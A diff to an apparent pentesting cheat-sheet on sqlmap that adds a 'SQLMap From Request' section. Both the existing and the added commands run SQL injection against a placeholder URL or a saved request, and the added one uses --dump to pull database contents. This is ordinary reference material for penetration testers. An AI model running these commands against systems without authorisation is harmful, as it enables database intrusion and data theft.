@@ -7,6 +7,10 @@ tags:
 ```
 sqlmap -u "<URL>" -p "<INJECT_PARAM>" --user-agent=SQLMAP --random-agent --threads=10 --risk=3 --level=5 --dbms="<KNOWN_DB_TECH>" --os="<OS>" --technique="UB" --batch
 ```
+# SQLMap From Request
+```
+sqlmap -r demorequest.txt -p "<inject_param>" --level=3 --dump --proxy=http://127.0.0.1:8080 --force-ssl
+```
 # Batch
 `--batch` will run in non-interactive mode, accepting all sqlmap defaults
 # Techniques
